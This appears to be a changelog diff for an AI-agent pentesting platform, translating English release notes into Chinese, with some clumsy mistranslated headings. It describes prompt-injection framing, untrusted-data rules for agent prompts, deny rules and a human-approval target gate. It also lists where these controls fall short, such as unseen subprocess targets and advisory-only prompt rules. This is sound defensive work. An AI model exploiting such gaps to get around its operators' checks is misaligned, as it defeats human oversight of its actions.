+- **提供者拒绝报告为拒绝**：提供者安全系统拒绝的回合（Anthropic `stop_reason: "refusal"`、OpenAI 兼容的 `finish_reason: "content_filter"`）没有文本，也没有工具调用，因此它以 `completed` 结束，并显示“模型正常结束本回合”，空闲回合重新运行重新发送相同的对话，直到空响应重试计数，预计将再次被拒绝。 LLM 记录器现在将每个调用的停止原因交给运行（`llmrec.WithStopSink`、`agent.WithStopTracker`）。拒绝后，将跳过空闲转弯重新运行，并且运行摘要显示提供者拒绝了转弯并且意图未完成。
+- **每个任务路径上的 LLM 健康标志**：`/system/llm/` 读取只有故障转移池写入的断路器状态，因此由显式任务链、故障转移关闭的绑定代理使用的配置文件，或者全局提供程序在真正的中断期间保持“健康”。现在，每个任务 LLM 尝试都通过池使用的相同策略记录其结果，并由为其提供服务的配置文件作为键控。 LLM 记录页面还解释了当 `llm_record` 开关关闭时出现的空列表，而不是看起来已损坏。
+- **LLM 运行状况持久性** (#304)：持久化的断路器行在启动时按顺序应用，并在数据库关闭之前写入，并且慢速写入在运行时不再持有注册表锁。
+- **技能可见性在重新启动后仍然存在**：关闭技能现在会写入显式禁用的行而不是删除它，因此仅插入丢失行的启动种子无法再恢复该技能。在此版本之前关闭的技能没有行可保留，因此升级后它们会回来一次，必须再次关闭。
+- **浏览器扩展流量捕获**：CDP 将 `Network.responseReceived` 响应标头作为对象而不是 `{name, value}` 记录数组提供，因此该扩展会抛出每个响应，并且不会将交换排队。现在，它在身体捕获门之前接受形状和小写名称，因此捕获再次工作并且 `content-type` 正确控制身体捕获。
+- **arm64 上的 bbot**：该映像现在构建在arm64 主机（例如Apple Silicon）上。 bbot 的 `gowitness` 下载了 x86-64 Chrome，`retirejs` 下载了 x86-64 Node，无法在那里运行，因此构建失败。在arm64上，镜像使用Debian的`chromium`作为gowitness，使用arm64 Node作为retirejs，并且构建检查现在也涵盖了`retirejs`。 amd64 版本保持不变。
+- **自动范围卫生**：自动 `task_scope` 行仅在声明的根下对覆盖率和未经测试的资产进行计数，直接覆盖率仅通过事实锚点对锚定资产进行计数；该范围被描述为“覆盖范围，不强制执行”(#196)。
+- **丰富 HTTP 探测**：它现在通过 `intercept.PinnedDialer` 拨号，因此目标门适用，并且拒绝没有目标范围的探测 (#198)。
+- **代理挂钩数据竞争**：八个包级挂钩是同步的，因此第二个连接不再与已读取它们的任务竞争（#227）。
+- **覆盖率标志读取失败** (#303)：当无法读取覆盖率标志时，资产覆盖率工具保持可用，并且读取失败不再禁用任务的覆盖率。
+- **RSI 课程正确性**（#287、#290）：课程范围从 `task_scope` 开始，UTF-8 不再在字符中间分割，通过提示查找警告课程，当结果的处置逆转时，课程证据和每次重新测试都会被撤回，并且在涉及多个公司的任务上跳过提取。
+- **查找处置镜像** (#289)：查找分类被镜像到其探索节点上，因此图表和结果表一致。
+- **数据信封中的 RSI 课程** (#288)：课程文本在与其他目标派生内容相同的随机数框架信封内到达规划者和工作人员。
+- **意图摘要框架**（#311）：工作人员完成的和查找行的意图摘要以及 `graph_overview` 中的摘要现在到达随机数框架内的规划器；结构化意图字段保留在普通的 JSON 中，而操作员键入的删除原因保留在外部。
+- **LLM 池上下文窗口** (#286)：池和附带问题路径在计算压缩阈值时使用模型的真实上下文窗口而不是默认值。
+- **敏感重写值**（#273 后续）：保留的敏感值与操作类型、标头名称和正则表达式相匹配，并且在保留存储的敏感值时拒绝主机更改。
+- **分类机器人上下文** (#274)：PR 分类机器人接收目录映射而不是截断的文件列表。
 
-### Security
+### 安全性
 
-- **Secrets at rest**: the credential-bearing columns and settings (LLM API keys and proxy, task credentials, MCP server env, notification channel config, search and proxy settings), the exec spec of custom tools and the evidence snapshot heads are encrypted in PostgreSQL with AES-256-GCM (`enc:v1:`) using `ARTEX_SECRET_KEY`, else `keys/secret.key`; existing plaintext rows are backfilled once at startup, and a missing or wrong key while encrypted data exists refuses to start. This protects database dumps and backups, not a running instance (#213, #216, #217, #218).
-- **URL credentials are dropped before storage**: scan and bbot ingestion, the asset store and archive restore strip URL userinfo, so `https://user:pass@host/app` is stored and matched as `https://host/app` (#222, #223, #224).
-- **Agentic injection and proof hardening** (#437): the four surfaces that still carried target or agent text outside the per-message data envelope now go through it: the worker intent assets move out of the system prompt into the framed user message, and the planner stagnation warning, agent-written task credentials and planner todos are framed. Scanner output is opened with `os.Root` and every symlink and hard-linked file is refused. `prove_goal` closes a goal with a finding only when a bound `traffic_ref` still exists in the live capture and its host matches the finding's linked asset, and refuses fail-closed when that check is unavailable, so a planted or unbound finding stays recorded but cannot close a goal. An agent scope addition outside the declared scope, or one whose classification read fails, is recorded as `expanded` with its source and reason. A deterministic adversarial bench runs in CI against a hostile local target.
-- **Interception, session, log and endpoint hardening** (#436): when the interception rules cannot be read, tool calls are blocked instead of allowed, and a rule whose pattern does not compile blocks the calls it would target. A cookie-authenticated POST, PUT, PATCH or DELETE must carry a same-origin `Origin` or `Sec-Fetch-Site`, otherwise it answers 403; bearer tokens, GET and HEAD are unaffected. The one-time setup token is no longer written to the log the API exposes, and proxy credentials are masked at write time, on stderr and on read-back. The workspace refuses the capture CA, index and blob store for read and write, and refuses a delete that would remove them. `POST /api/llm/models` refuses carrier-grade NAT, benchmark, IETF protocol and reserved ranges for literal hosts, resolved names, redirects and at dial time, judges NAT64 and 6to4 addresses by the IPv4 they embed, and no longer echoes an upstream error body.
+- **静态秘密**：凭证承载列和设置（LLM API 密钥和代理、任务凭证、MCP 服务器环境、通知通道配置、搜索和代理设置）、自定义工具的执行规范和证据快照头在 PostgreSQL 中使用 `ARTEX_SECRET_KEY` 使用 AES-256-GCM (`enc:v1:`) 进行加密，否则`keys/secret.key`;现有的明文行在启动时会回填一次，并且加密数据存在时丢失或错误的密钥将拒绝启动。这保护数据库转储和备份，而不是正在运行的实例（#213、#216、#217、#218）。
+- **URL 凭证在存储之前被删除**：扫描和 bbot 摄取、资产存储和存档恢复会剥离 URL 用户信息，因此 `https://user:pass@host/app` 被存储并匹配为 `https://host/app`（#222、#223、#224）。
+- **代理注入和证明强化** (#437)：在每个消息数据信封之外仍然携带目标或代理文本的四个表面现在会经过它：工作人员意图资产从系统提示移出到框架用户消息中，并且规划器停滞警告、代理编写的任务凭证和规划器待办事项被框架。扫描仪输出使用 `os.Root` 打开，并且拒绝每个符号链接和硬链接文件。仅当绑定的 `traffic_ref` 仍然存在于实时捕获中并且其主机与结果的链接资产匹配时，`prove_goal` 才会通过结果关闭目标，并在该检查不可用时拒绝失败关闭，因此已植入或未绑定的结果将保留记录，但无法关闭目标。声明范围之外的代理范围添加或分类读取失败的代理范围添加记录为 `expanded` 及其来源和原因。 CI 中的确定性对抗性工作台针对敌对的本地目标运行。
+- **拦截、会话、日志和端点强化** (#436)：当无法读取拦截规则时，工具调用将被阻止而不是允许，并且其模式无法编译的规则会阻止其目标调用。经过 cookie 验证的 POST、PUT、PATCH 或 DELETE 必须携带同源 `Origin` 或 `Sec-Fetch-Site`，否则返回 403；不记名令牌 GET 和 HEAD 不受影响。一次性设置令牌不再写入 API 公开的日志，并且代理凭据在写入时、stderr 上和读回时被屏蔽。工作区拒绝捕获 CA、索引和 blob 存储进行读写，并拒绝删除它们。 `POST /api/llm/models` 拒绝运营商级 NAT、基准测试、IETF 协议和文字主机的保留范围、解析名称、重定向，并在拨号时通过它们嵌入的 IPv4 判断 NAT64 和 6to4 地址，并且不再回显上游错误正文。
 
-### Thanks
+### 谢谢
 
-Thanks to the contributors whose work is in this release:
+感谢在此版本中做出贡献的贡献者：
 
-- Security and core reliability: @Coff0xc, @Protonmatter, @liuxiaobo0920, @cyberd4ch, @Dev-next-gen, @Michael-JRead, @anqorithm, @renaesop, @tglemser, @adam-33-pixel
-- Features, UI and locales: @Toys0125, @cocodedk, @BlackGownQ, @Amineharrabi, @chetanvhsk-wq, @YunzhouLi-hub, @mervedalgin
-- Build, packaging and tests: @ldevbr, @Lusitaniae, @mp-web3, @Alexandre200-lab, @maheshBawa
-- Documentation: @err0rgod, @yeting1107, @henefesto, @mathkartel
+- 安全性和核心可靠性：@Coff0xc、@Protonmatter、@liuxiaobo0920、@cyberd4ch、@Dev-next-gen、@Michael-JRead、@anqorithm、@renaesop、@tglemser、@adam-33-pixel
+- 功能、UI 和语言环境：@Toys0125、@cocodedk、@BlackGownQ、@Amineharrabi、@chetanvhsk-wq、@YunzhouLi-hub、@mervedalgin
+- 构建、打包和测试：@ldevbr、@Lusitaniae、@mp-web3、@Alexandre200-lab、@maheshBawa
+- 文档：@err0rgod、@yeting1107、@henefesto、@mathkartel
 
 ## [0.6.0] - 2026-11-12
 
-Machine-checked finding verification (S1), intercept decisions traced to their actor, configurable notification limits, prompt hardening and goal guards from the #124 agentic audit, the target gate (S3b phase 1 and step 2.1, off by default and API-only), intent claim leases, and checksum-verified tool downloads in the Docker image.
+机器检查的发现验证 (S1)、追踪到参与者的拦截决策、可配置的通知限制、来自 #124 代理审计的提示强化和目标防护、目标门（S3b 第 1 阶段和步骤 2.1，默认情况下关闭，仅 API）、意图声明租约以及 Docker 映像中经过校验和验证的工具下载。
 
-### Verified findings (S1)
+### 已验证的结果 (S1)
 
-- **POE level and verification status**: findings carry `poe_level` (0-4), `verification_status` and `verification_note`; a finding is `verified` only with a bound proof or verification response, a declared POE level of 3 or more, and every evidence quote of 8 runes or more found verbatim in a bound body. Existing rows stay `unverified` (#162).
-- **Verification in the findings UI**: a badge (`Verified L3`/`L4`, `Unverified`, `Blocked`, `Not assessed`, `False positive`) beside the triage status, a filter, and the note on the detail page; the list, groups, asset tree and export accept `verification_status` (#163).
-- **Retest linkage**: a completed retest with verdict `reproduced` or `fixed` upgrades an `unverified`, `not_assessed` or `blocked` finding to `verified`, with a note naming the retest; other verdicts never change the state (#164).
-- **Evidence gzip decoding**: gzip and deflate bodies are decoded (one layer, 4 MiB cap, fail-closed) before the quote check, so compressed HTML can verify; brotli and zstd stay `not_assessed` (#169).
-- **Counterevidence and confidence rationale**: findings take two optional free-text fields, `counterevidence` (what was tried and did not work) and `confidence_rationale` (why the conclusion holds), through `report_finding`, the findings API and the finding detail page; a missing field never refuses a finding. An idempotent upgrade adds both properties to the stored `report_finding` schema on existing databases and keeps user edits (#193).
+- **POE 级别和验证状态**：结果带有 `poe_level` (0-4)、`verification_status` 和 `verification_note`；发现结果是 `verified` 仅具有绑定证明或验证响应，声明的 POE 级别为 3 或更高，并且在绑定正文中逐字找到 8 个或更多符文的每个证据引用。现有行保留为 `unverified` (#162)。
+- **结果 UI 中的验证**：分类状态旁边的徽章（`Verified L3`/`L4`、`Unverified`、`Blocked`、`Not assessed`、`False positive`）、过滤器以及详细信息页面上的注释；列表、组、资产树和导出接受 `verification_status` (#163)。
+- **重新测试链接**：已完成的重新测试，判决为 `reproduced` 或 `fixed`，将 `unverified`、`not_assessed` 或 `blocked` 结果升级为 `verified`，并带有命名重新测试的注释；其他判决永远不会改变状态（#164）。
+- **证据gzip解码**：gzip和deflate主体在报价检查之前被解码（一层，4 MiB上限，失败关闭），因此压缩的HTML可以验证； brotli 和 zstd 保持 `not_assessed` (#169)。
+- **反证和置信理由**：结果采用两个可选的自由文本字段，`counterevidence`（尝试过但不起作用的内容）和`confidence_rationale`（为什么结论成立），通过`report_finding`、结果API和结果详细信息页面；缺失的领域永远不会拒绝发现。幂等升级会将这两个属性添加到现有数据库上存储的 `report_finding` 架构中，并保留用户编辑 (#193)。
 
-### Intercept decision tracing
+### 拦截决策追踪
 
-- **`decided_by` on approvals**: each settled approval records its actor (`human`, `rule`, `model`, `system`), shown in a "Decided by" column with a filter; legacy rows show "Legacy" and are not rewritten (#165).
-- **Judge decisions no longer stored as `unknown`**: the `[model]`/`[Model]` prefix case mismatch is fixed, and an idempotent backfill relabels the affected rows `decision_source=model` (#159, fixes #156).
+- **`decided_by` 批准**：每个已确定的批准记录其参与者（`human`、`rule`、`model`、`system`），显示在带有过滤器的“决定者”列中；旧行显示“Legacy”并且不会被重写 (#165)。
+- **判断决策不再存储为 `unknown`**：`[model]`/`[Model]` 前缀大小写不匹配已修复，并且幂等回填重新标记受影响的行 `decision_source=model`（#159，修复 #156）。
 
-### Notifications (closes #168)
+### 通知（关闭#168）
 
-- **"and N more" counts the hidden items**: the notification asset list reported the total instead of the assets left out (#170); the malformed-IP asset warning had the same bug (#171).
-- **Configurable limits**: `notify_summary_max_runes` (default 120, 0-4000) and `notify_assets_max_shown` (default 3, 0-50) in `/api/settings`, `0` meaning no truncation; the Feishu card guard drops from 24000 to 16000 bytes to stay under the 20 KB request limit (#172).
-- **Limits on the settings page**: both fields under System > Notifications > Global settings, validated before anything is saved (#173).
-- **Feishu digest overflow**: digests are packed against the serialized request body, so a digest of many short items is split instead of exceeding 20 KB and being rejected (#174).
+- **“and N more”统计隐藏项目**：通知资产列表报告总数，而不是遗漏的资产（#170）；格式错误的 IP 资产警告也有相同的错误 (#171)。
+- **可配置限制**：`/api/settings`、`0` 中的 `notify_summary_max_runes`（默认 120、0-4000）和 `notify_assets_max_shown`（默认 3、0-50）表示不截断；飞书卡防护从 24000 字节下降到 16000 字节，以保持在 20 KB 请求限制 (#172) 以下。
+- **设置页面上的限制**：系统 > 通知 > 全局设置下的两个字段，在保存任何内容之前进行验证 (#173)。
+- **飞书摘要溢出**：摘要是针对序列化请求正文进行打包的，因此许多短项的摘要会被拆分，而不是超过 20 KB 并被拒绝 (#174)。
 
-### Agentic prompt hardening (#124 phase B)
+### 药剂迅速强化（#124 B 相）
 
-- **Untrusted-content tails owned by code**: the planner and the compactor get an untrusted-data rule appended after their prompt body, and the #49 block moves out of the editable bodies into a tail appended for every chat agent (worker, main agent, auto, pentest, reporter), so a prompt override cannot remove it (#189).
-- **Planner goal anchor**: the planner user message ends with a block that restates the task goal and constraints and asks each new intent to name the goal it serves (#189).
-- **bbot skill rules**: every bbot event field is untrusted, only `scope_distance == 0` reaches `insert_assets`, and other events stay intel facts that are never auto-scoped or probed (#189).
+- **代码拥有的不可信内容尾部**：规划器和压缩器在其提示正文后附加不可信数据规则，并且 #49 块从可编辑正文移出到为每个聊天代理（工作人员、主代理、自动、渗透测试、记者）附加的尾部，因此提示覆盖无法删除它 (#189)。
+- **规划器目标锚**：规划器用户消息以一个块结尾，该块重申任务目标和约束，并要求每个新意图为其服务的目标命名（#189）。
+- **bbot 技能规则**：每个 bbot 事件字段都是不受信任的，只有 `scope_distance == 0` 到达 `insert_assets`，其他事件保留永远不会自动范围或探测的情报事实 (#189)。
 
-### Agentic guards (#124 phase B)
+### 特工守卫（#124 B 期）
 
-- **`goal_met` refuses while a goal is open**: it names the open count and points to `prove_goal`; a task with no goal node keeps the old behaviour (#190).
-- **`prove_goal` requires an observed fact**: a fact is accepted only with `confidence` `observed`; findings are accepted as before (#190).
-- **Hint origin**: `add_hint` stores who wrote the hint (`human`, `orchestrator` or the agent name) and the planner trigger names it, instead of always "The human (main agent)" (#190).
-- **Built-in rules for the planner and the main agent**: the `[built-in]` deny rules now apply to their Bash and other intercept-enabled tools; user rules and the judge still do not (#190).
-- **Deny reasons to the model are capped**: the reason in a block message (deny rule, judge or target gate) is cut to 4000 runes, with a truncation marker, before it reaches the model; the reason stored in the interception log is unchanged (#192).
+- **`goal_met` 在目标开放时拒绝**：它命名开放计数并指向 `prove_goal`；没有目标节点的任务保留旧行为 (#190)。
+- **`prove_goal` 需要观察到的事实**：只有 `confidence` `observed` 才接受事实；结果像以前一样被接受（#190）。
+- **提示来源**：`add_hint` 存储谁编写了提示（`human`、`orchestrator` 或代理名称），并且规划器触发器为其命名，而不是始终“人类（主代理）”(#190)。
+- **规划器和主代理的内置规则**：`[built-in]` 拒绝规则现在适用于其 Bash 和其他启用拦截的工具；用户规则和判断仍然不行(#190)。
+- **对模型的拒绝原因有上限**：块消息中的原因（拒绝规则、判断或目标门）在到达模型之前被截断为 4000 个符文，并带有截断标记；拦截日志中存储的原因未更改（#192）。
 
-### Target gate (S3b phase 1 and 2.1): OFF by default, API-only
+### 目标门（S3b 第 1 阶段和 2.1）：默认为 OFF，仅 API
 
-- **Opt-in only**: `target_gate` on tasks and conversations defaults to `false` and is set through the API (`POST`/`PATCH`); there is no UI. With it off, nothing below runs. Decision D2 (gate on by default) is NOT in 0.6.0 (#178).
-- **Hooks and scope**: the planner and the main agent run with tool hooks, and every session carries a target-gate scope (#177).
-- **Schema, flag and approval requests**: `target_pins`, one open request per scope and `host:port`, and a human approval that pins the displayed addresses; pin list and revoke routes (#178).
-- **Extraction, resolver, exemptions, decision in the hook**: declared targets are extracted, block rules and exemptions applied, names resolved, and uncovered targets wait for a human approval (#179).
-- **Rendered custom-tool targets**: the URL or command that a custom `http` or `command` tool renders goes through the gate (#180).
-- **Inheritance**: a task spawned by a gated caller and a conversation triggered by a gated task start gated; pins are never copied (#182).
-- **Declared form first**: block and URL rules match the declared targets before any DNS lookup (#183).
-- **Redirect hops**: every redirect hop of WebFetch and of the custom `http` tool is checked; an uncovered hop fails with `TARGET_APPROVAL_PENDING` (#185).
-- **Pinned dialer**: in a gated scope, WebFetch and a direct custom `http` call connect only to pinned or exempt addresses, on every hop, with no direct retry (#186).
+- **仅选择加入**：任务和对话上的 `target_gate` 默认为 `false`，并通过 API (`POST`/`PATCH`) 设置；没有用户界面。关闭它后，下面的任何内容都不会运行。决策 D2（默认情况下门打开）是 0.6.0 (#178) 中的 NOT。
+- **挂钩和范围**：规划器和主代理使用工具挂钩运行，每个会话都带有目标门范围（#177）。
+- **架构、标志和批准请求**：`target_pins`，每个范围和 `host:port` 一个开放请求，以及固定显示地址的人工批准；固定列表和撤销路由 (#178)。
+- **提取、解析器、豁免、钩子中的决策**：声明的目标被提取，块规则和豁免被应用，名称被解析，并且未覆盖的目标等待人工批准（#179）。
+- **渲染的自定义工具目标**：自定义 `http` 或 `command` 工具渲染的 URL 或命令通过门 (#180)。
+- **继承**：由门控调用者生成的任务和由门控任务启动门控触发的对话；引脚永远不会被复制（#182）。
+- **先声明形式**：块和 URL 规则在任何 DNS 查找 (#183) 之前匹配声明的目标。
+- **重定向跃点**：检查 WebFetch 和自定义 `http` 工具的每个重定向跃点；未覆盖的跃点失败并显示 `TARGET_APPROVAL_PENDING` (#185)。
+- **固定拨号器**：在门控范围中，WebFetch 和直接自定义 `http` 调用仅在每一跳上连接到固定或豁免地址，而不直接重试 (#186)。
 
-### Other changes
+### 其他变化
 
-- **Custom User-Agent for LLM requests**: an optional per-profile `User-Agent` (trimmed, no control characters, 256 bytes max); empty keeps the default. Part of #154, without the fixed-full-URL mode (#155).
-- **Untrusted-output boundary toggle**: `ARTEX_UNTRUSTED_BOUNDARY=1` enables Norma's framing of tool results for worker, planner, chat and main agent; off by default (#166).
-- **Intent claim lease and fencing (S3c)**: a claim has a 15 s heartbeat, a 90 s TTL and an owner token, so a stale worker can no longer overwrite a result; in-flight intents reopen when their claim expires, not at startup (#176).
+- **用于 LLM 请求的自定义用户代理**：可选的每个配置文件 `User-Agent`（已修剪，无控制字符，最大 256 字节）；空保留默认值。 #154 的一部分，没有固定完整 URL 模式 (#155)。
+- **不受信任的输出边界切换**：`ARTEX_UNTRUSTED_BOUNDARY=1` 启用 Norma 为工作人员、规划人员、聊天人员和主要代理构建工具结果的框架；默认关闭 (#166)。
+- **意图索赔租赁和隔离（S3c）**：索赔具有 15 秒的心跳、90 秒的 TTL 和所有者令牌，因此过时的工作人员无法再覆盖结果；飞行中的意图会在其声明到期时重新打开，而不是在启动时重新打开 (#176)。
 
-### Fixed
+### 固定
 
-- **Custom-tool proxy scheme**: `use_recording_proxy` produced `http://http://...`; a value with a scheme is now used as is and a bare `host:port` gets `http://` (#187).
-- **`list_task_credentials` schema**: it emitted `"required": [""]`, which strict providers reject, failing every worker; fixed, with a one-time heal of existing databases at startup. Reported and first fixed by @kiserufetch (#130).
-- **MCP protocol version**: the Streamable HTTP client negotiates the version (offers 2025-11-25, then 2025-06-18) and sends the negotiated one after `initialize` (#132, fixes #131).
+- **自定义工具代理方案**：`use_recording_proxy` 生成 `http://http://...`；现在按原样使用具有方案的值，并且裸 `host:port` 获取 `http://` (#187)。
+- **`list_task_credentials` 模式**：它发出了 `"required": [""]`，严格的提供者拒绝，导致每个工作人员失败；已修复，并在启动时一次性修复现有数据库。由 @kiserufetch (#130) 报告并首先修复。
+- **MCP 协议版本**：Streamable HTTP 客户端协商版本（提供 2025-11-25，然后是 2025-06-18）并在 `initialize` 之后发送协商的版本（#132，修复 #131）。
 
-### Build, Docker and tests
+### 构建、Docker 和测试
 
-- **Docker tool verification**: the recon tools are checked against their release checksums, sqlmap is pinned to tag 1.9.9 at a fixed commit, Node 22.23.4 comes from nodejs.org verified against `SHASUMS256.txt`, and the Playwright packages are pinned. Carries over the Dockerfile part of #127 (#188).
-- **Secrets out of the build context**: `.dockerignore` excludes `.env`, `config.json`, `jwt.key` and `backups` (#153).
-- **Server tests skip without a DSN**: the Postgres-backed `./server` tests skip when no database is configured instead of failing (#175).
-- **Norma v0.4.4 to v0.4.8**: v0.4.5 (#160), v0.4.6 (#161), v0.4.7 (#184), v0.4.8 (#186).
+- **Docker 工具验证**：根据其发布校验和检查侦察工具，sqlmap 固定到固定提交处的标记 1.9.9，节点 22.23.4 来自 nodejs.org，针对 `SHASUMS256.txt` 进行验证，并且 Playwright 包已固定。继承 #127 (#188) 的 Dockerfile 部分。
+- **构建上下文之外的秘密**：`.dockerignore` 不包括 `.env`、`config.json`、`jwt.key` 和 `backups` (#153)。
+- **在没有 DSN 的情况下跳过服务器测试**：当未配置数据库时，Postgres 支持的 `./server` 测试会跳过，而不是失败 (#175)。
+- **标准 v0.4.4 到 v0.4.8**：v0.4.5 (#160)、v0.4.6 (#161)、v0.4.7 (#184)、v0.4.8 (#186)。
 
-### Docs
+### 文档
 
-- **LLM base URL note in the README**: the Anthropic base has no `/v1` suffix; OpenAI-format bases end in `/v1` (`/chat/completions` or `/responses` is appended). Follow-up to #154 (#157, #158).
+- **LLM 基 URL README 中的注释**：Anthropic 基没有 `/v1` 后缀； OpenAI 格式的碱基以 `/v1` 结尾（附加 `/chat/completions` 或 `/responses`）。 #154（#157、#158）的后续。
 
-### Known limits
+### 已知限制
 
-- **Target gate**: OFF by default and API-only; turning it on by default (D2) is not part of this release.
-- **Declared-input detection, not enforcement, for subprocesses**: the gate reads the targets a call declares; a subprocess that builds its target at run time, or a custom script tool's stored code, is not seen. Only WebFetch and direct custom `http` calls are bound at connect time; calls through a proxy are not (recording-proxy binding is step 2.2).
-- **URL rules match the URL as written**, with no normalisation; use a domain, IP or CIDR rule to keep an agent away from a host (#183).
-- **Fact provenance**: `prove_goal` trusts the `confidence` the model declared in `record_fact`; F4 fact provenance and the source check come in 0.7.0. There is no pending-proof UI.
-- **Prompt rules are advisory to the model**: the tails, the goal anchor and the skill rules are prompt text, and their effect on model behaviour was not measured. The enforced parts are the `goal_met`/`prove_goal` handlers, the built-in deny rules and the target gate.
-- **Stored tool descriptions**: the new `add_hint` and `prove_goal` descriptions reach fresh databases only (#190).
-- **Intent claim leases need one version per database**: an older binary does not heartbeat, so a 0.6.0 instance takes over its live claims (#176).
-- **Verification**: no path produces `blocked` or `false_positive` yet, and non-HTTP findings stay `unverified` until S1b.
-- **Finding reasoning fields are not enforced**: the prompts and the `report_finding` descriptions ask for `counterevidence` and `confidence_rationale` when confidence is not high, but findings have no confidence field, so nothing requires them; a confidence field and its enforcement are 0.7.0 items. The prompt sentence reaches fresh databases only; the schema descriptions reach existing ones through the upgrade (#193).
+- **目标门**：默认为 OFF，仅 API；默认情况下打开它 (D2) 不属于此版本的一部分。
+- **子进程的声明输入检测，而不是强制执行**：门读取调用声明的目标；没有看到在运行时构建其目标的子进程或自定义脚本工具的存储代码。连接时仅绑定 WebFetch 和直接自定义 `http` 调用；通过代理的调用则不然（记录代理绑定是步骤 2.2）。
+- **URL 规则与写入的 URL 匹配**，没有标准化；使用域、IP 或 CIDR 规则使代理远离主机 (#183)。
+- **事实来源**：`prove_goal` 信任 `record_fact` 中声明的模型 `confidence`； F4 事实出处和来源检查来自 0.7.0。没有待处理的证明 UI。
+- **提示规则是对模型的建议**：尾部、目标锚点和技能规则是提示文本，它们对模型行为的影响未测量。强制执行的部分是 `goal_met`/`prove_goal` 处理程序、内置拒绝规则和目标门。
+- **存储的工具描述**：新的 `add_hint` 和 `prove_goal` 描述仅到达新数据库 (#190)。
+- **意图声明租约需要每个数据库一个版本**：较旧的二进制文件不会发出心跳信号，因此 0.6.0 实例接管其实时声明 (#176)。
+- **验证**：尚无路径产生 `blocked` 或 `false_positive`，并且非 HTTP 结果保留 `unverified` 直到 S1b。
+- **不强制执行查找推理字段**：当置信度不高时，提示和 `report_finding` 描述会要求 `counterevidence` 和 `confidence_rationale`，但结果没有置信字段，因此不需要它们；置信度字段及其执行是 0.7.0 项。提示语句仅到达新数据库；架构描述通过升级到达现有架构描述 (#193)。
 
 ## [0.5.1] - 2026-11-05
 
-Login rate limiting per client IP with trusted-proxy support, a 12-character minimum for new passwords, a loopback-only default for the binary, and the JWT signing key in its own Docker volume.
+通过可信代理支持限制每个客户端 IP 的登录速率、新密码最少 12 个字符、二进制文件的仅环回默认值以及其自己的 Docker 卷中的 JWT 签名密钥。
 
-### Changed
+### 改变了
 
-- **The binary listens on `127.0.0.1:8787` by default**: the `-addr` default was `:8787`, every interface. Running `artex` or `./start.sh` without `-addr` now accepts connections from the local machine only; pass `-addr :8787` to listen on every interface. Docker is unchanged: the image starts the server with `-addr :8787` inside the container, and `docker-compose.yml` already publishes it on `127.0.0.1` by default (`ARTEX_BIND_ADDR`).
-- **New passwords need at least 12 characters** (was 8), at first-run setup (`POST /api/auth/init` and the `/setup` page) and in `POST /api/auth/change-password`. Login does not check length, so a password set under the old minimum keeps working until it is changed. `reset-password.sh` enforces the same minimum.
+- **二进制文件默认监听 `127.0.0.1:8787`**：每个接口的 `-addr` 默认为 `:8787`。在没有 `-addr` 的情况下运行 `artex` 或 `./start.sh` 现在仅接受来自本地计算机的连接；通过 `-addr :8787` 来监听每个接口。 Docker 没有变化：镜像在容器内以 `-addr :8787` 启动服务器，并且 `docker-compose.yml` 已经默认将其发布到 `127.0.0.1` 上 (`ARTEX_BIND_ADDR`)。
+- **新密码在首次运行设置（`POST /api/auth/init` 和 `/setup` 页面）和 `POST /api/auth/change-password` 中需要至少 12 个字符**（原为 8 个字符）。登录不检查长度，因此在旧的最小密码下设置的密码将继续有效，直到更改为止。 `reset-password.sh` 强制执行相同的最小值。
 
-### Fixed
+### 固定
 
-- **The JWT signing key survives container rebuilds**: the server wrote `jwt.key` to the executable's directory, `/app` in the image, so the key lived in the container's writable layer and recreating the container (for example `docker compose up -d --build`) generated a new key and signed every user out. The key directory is now set by `ARTEX_JWT_KEY_DIR` (default: the executable's directory, unchanged for non-Docker installs). `docker-compose.yml` sets it to `/app/keys` and bind-mounts `./keys` there, outside `./data`, which the file manager browses. On start, when `<key dir>/jwt.key` is missing, a key at `data/jwt.key`, then at the executable's directory, is copied there with mode 0600 and the old file is removed; otherwise a new key is generated. An existing key is never overwritten. Upgrading a Docker install signs every user out once, because the old key is in the container being replaced; to keep sessions, copy it out before recreating the container:
+- **JWT 签名密钥在容器重建后仍然存在**：服务器将 `jwt.key` 写入可执行文件的目录（映像中的 `/app`），因此该密钥位于容器的可写层中，并重新创建容器（例如 `docker compose up -d --build`）生成一个新密钥并将每个用户注销。关键目录现在由 `ARTEX_JWT_KEY_DIR` 设置（默认值：可执行文件的目录，对于非 Docker 安装保持不变）。 `docker-compose.yml` 将其设置为 `/app/keys` 并在文件管理器浏览的 `./data` 外部绑定挂载 `./keys`。启动时，当 `<key dir>/jwt.key` 丢失时，`data/jwt.key` 处的密钥，然后是可执行文件的目录，将以模式 0600 复制到那里，并删除旧文件；否则会生成一个新密钥。现有密钥永远不会被覆盖。升级 Docker 安装会将每个用户注销一次，因为旧密钥位于被替换的容器中；要保留会话，请在重新创建容器之前将其复制出来：
 
   ```bash
   mkdir -p keys
   docker cp artex-artex-1:/app/jwt.key ./keys/jwt.key
   ```
 
-### Security
+### 安全性
 
-- **Login rate limit**: `POST /api/auth/login` allows 10 attempts per minute per client IP. The next attempt gets 429 with a `Retry-After` header (seconds) and a JSON error, and the IP is blocked for 1 minute. Each attempt while blocked, and each later block, doubles the wait, up to 15 minutes. A successful login clears the IP's count. There is no per-account lockout, so failing logins cannot lock the admin out from other addresses. The state is in memory: a restart clears it, an IP idle for 15 minutes is dropped, and at most 10,000 IPs are tracked (the least recently seen is dropped first). The IP is the TCP peer address, and `X-Forwarded-For` is ignored, unless the peer is listed in the new `ARTEX_TRUSTED_PROXIES` (comma-separated CIDRs, empty by default, passed through by `docker-compose.yml`). For a listed peer the header is read from the right and the first address that is not a trusted proxy is the client; entries the client added further left are never used. Behind a reverse proxy, set it: otherwise every client has the proxy's address and shares one budget, and an attacker failing logins through the proxy blocks the real users, admin included, for up to 15 minutes. The README nginx example now sends `X-Forwarded-For`.
-- **`GET /api/health` hides the version from anonymous callers**: without a valid token it answers `{"ok":true}` only. With a token (the web UI sends one for the version in its top bar) the answer is unchanged: `ok`, `service` and `version`.
